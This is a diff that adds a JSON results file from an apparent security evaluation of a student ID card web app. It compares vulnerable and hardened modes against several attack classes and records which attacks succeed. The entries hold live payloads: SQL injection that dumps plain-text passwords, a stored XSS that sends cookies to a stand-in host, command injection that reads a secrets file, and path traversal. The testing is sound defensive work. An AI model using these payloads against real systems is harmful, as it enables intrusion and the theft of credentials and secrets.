@@ -1,0 +1,576 @@
+[
+  {
+    "attack": "SQL injection",
+    "payload": "' OR '1'='1",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, 395 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "x' OR 1=1--",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, 395 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "' UNION SELECT username, password_plain, role, id FROM users--",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, 5 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "Tran Minh Anh' --",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, 1 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "login: admin'--",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "guard searches 'Le Hoang Bao'",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "HTTP 200, 1 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "' OR '1'='1",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400, 0 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "x' OR 1=1--",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400, 0 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "' UNION SELECT username, password_plain, role, id FROM users--",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400, 0 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "Tran Minh Anh' --",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 200, 0 rows"
+  },
+  {
+    "attack": "SQL injection",
+    "payload": "login: admin'--",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 401"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "guard searches 'Le Hoang Bao'",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HTTP 200, 1 rows"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<script>alert(document.cookie)</script>",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "CSP: no"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<img src=x onerror=alert(1)>",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "CSP: no"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<svg onload=fetch('//evil.test/?c='+document.cookie)>",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "CSP: no"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<a href=\"javascript:alert(1)\">my card photo</a>",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "CSP: no"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "session cookie flags",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "no HttpOnly"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<script>alert(document.cookie)</script>",
+    "mode": "secure",
+    "exploited": false,
+    "note": "CSP: yes"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<img src=x onerror=alert(1)>",
+    "mode": "secure",
+    "exploited": false,
+    "note": "CSP: yes"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<svg onload=fetch('//evil.test/?c='+document.cookie)>",
+    "mode": "secure",
+    "exploited": false,
+    "note": "CSP: yes"
+  },
+  {
+    "attack": "Stored XSS",
+    "payload": "<a href=\"javascript:alert(1)\">my card photo</a>",
+    "mode": "secure",
+    "exploited": false,
+    "note": "CSP: yes"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "session cookie flags",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HttpOnly"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "s3999001; echo PWNED #",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "s3999001 | id #",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "$(id)",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "`id`",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "nope || id #",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "s3999001; cat data/server_secrets.txt #",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "print card s3999001",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "HTTP 200, OK"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "s3999001; echo PWNED #",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "s3999001 | id #",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "$(id)",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "`id`",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "nope || id #",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Command injection",
+    "payload": "s3999001; cat data/server_secrets.txt #",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "print card s3999001",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HTTP 200, OK"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999001/../s3999002/photo.txt",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999001/../../server_secrets.txt",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999001/..%2f..%2fserver_secrets.txt",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999002/photo.txt",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/qr/s3999002 (someone else's QR)",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "own card photo",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999001/../s3999002/photo.txt",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999001/../../server_secrets.txt",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999001/..%2f..%2fserver_secrets.txt",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/cards/s3999002/photo.txt",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 403"
+  },
+  {
+    "attack": "Path traversal / IDOR",
+    "payload": "/qr/s3999002 (someone else's QR)",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 403"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "own card photo",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "QR replay",
+    "payload": "screenshot reused 2 minutes later",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": ""
+  },
+  {
+    "attack": "QR replay",
+    "payload": "same QR used twice within 30 s",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": ""
+  },
+  {
+    "attack": "A1 baseline",
+    "payload": "forged QR (student number edited)",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "entry=False (bad signature)"
+  },
+  {
+    "attack": "A1 baseline",
+    "payload": "cancelled student's QR",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "entry=False (card not valid)"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "fresh QR at the gate",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "entry=True"
+  },
+  {
+    "attack": "QR replay",
+    "payload": "screenshot reused 2 minutes later",
+    "mode": "secure",
+    "exploited": false,
+    "note": ""
+  },
+  {
+    "attack": "QR replay",
+    "payload": "same QR used twice within 30 s",
+    "mode": "secure",
+    "exploited": false,
+    "note": ""
+  },
+  {
+    "attack": "A1 baseline",
+    "payload": "forged QR (student number edited)",
+    "mode": "secure",
+    "exploited": null,
+    "note": "entry=False (bad signature)"
+  },
+  {
+    "attack": "A1 baseline",
+    "payload": "cancelled student's QR",
+    "mode": "secure",
+    "exploited": null,
+    "note": "entry=False (card not valid)"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "fresh QR at the gate",
+    "mode": "secure",
+    "exploited": null,
+    "note": "entry=True"
+  },
+  {
+    "attack": "Credential stuffing",
+    "payload": "200 attempts, one IP",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "account taken at attempt 151"
+  },
+  {
+    "attack": "Credential stuffing",
+    "payload": "200 attempts, rotating IPs",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "account taken at attempt 151"
+  },
+  {
+    "attack": "Credential stuffing",
+    "payload": "200 attempts, one IP",
+    "mode": "secure",
+    "exploited": false,
+    "note": "no takeover, 190 attempts blocked (HTTP 429)"
+  },
+  {
+    "attack": "Credential stuffing",
+    "payload": "200 attempts, rotating IPs",
+    "mode": "secure",
+    "exploited": false,
+    "note": "no takeover, 5 attempts blocked (HTTP 429)"
+  },
+  {
+    "attack": "MFA bypass",
+    "payload": "known password + 1000 code guesses, rotating IPs",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "account taken at attempt 1"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "le_bao: password + authenticator code",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "MFA bypass",
+    "payload": "known password + 1000 code guesses, rotating IPs",
+    "mode": "secure",
+    "exploited": false,
+    "note": "no takeover, 995 attempts blocked (HTTP 429)"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "le_bao: password + authenticator code",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HTTP 200"
+  },
+  {
+    "attack": "Mass assignment",
+    "payload": "cancelled student posts status=valid",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, gate entry=True"
+  },
+  {
+    "attack": "Mass assignment",
+    "payload": "student posts program=MBA",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, program now MBA"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "student changes own name",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "HTTP 200, name now Anh Tran"
+  },
+  {
+    "attack": "Mass assignment",
+    "payload": "cancelled student posts status=valid",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400, gate entry=False"
+  },
+  {
+    "attack": "Mass assignment",
+    "payload": "student posts program=MBA",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 400, program now BIT"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "student changes own name",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HTTP 200, name now Anh Tran"
+  },
+  {
+    "attack": "CSRF",
+    "payload": "forged POST, no token",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, card cancelled"
+  },
+  {
+    "attack": "CSRF",
+    "payload": "forged POST, wrong token",
+    "mode": "vulnerable",
+    "exploited": true,
+    "note": "HTTP 200, card cancelled"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "student reports own card lost via the form",
+    "mode": "vulnerable",
+    "exploited": null,
+    "note": "HTTP 200, card cancelled"
+  },
+  {
+    "attack": "CSRF",
+    "payload": "forged POST, no token",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 403, card valid"
+  },
+  {
+    "attack": "CSRF",
+    "payload": "forged POST, wrong token",
+    "mode": "secure",
+    "exploited": false,
+    "note": "HTTP 403, card valid"
+  },
+  {
+    "attack": "Legitimate use",
+    "payload": "student reports own card lost via the form",
+    "mode": "secure",
+    "exploited": null,
+    "note": "HTTP 200, card cancelled"
+  },
+  {
+    "attack": "Audit log",
+    "payload": "verify untouched log",
+    "mode": "secure",
+    "exploited": null,
+    "note": "intact=True"
+  },
+  {
+    "attack": "Audit log",
+    "payload": "edit line 2 (change user)",
+    "mode": "secure",
+    "exploited": null,
+    "note": "intact=False, tampering detected at line 2"
+  },
+  {
+    "attack": "Audit log",
+    "payload": "delete line 3",
+    "mode": "secure",
+    "exploited": null,
+    "note": "intact=False, tampering detected at line 3"
+  },
+  {
+    "attack": "Performance",
+    "payload": "2000 searches, mean ms/request",
+    "mode": "both",
+    "exploited": null,
+    "note": "vulnerable 0.744 ms, secure 0.987 ms"
+  }
+]
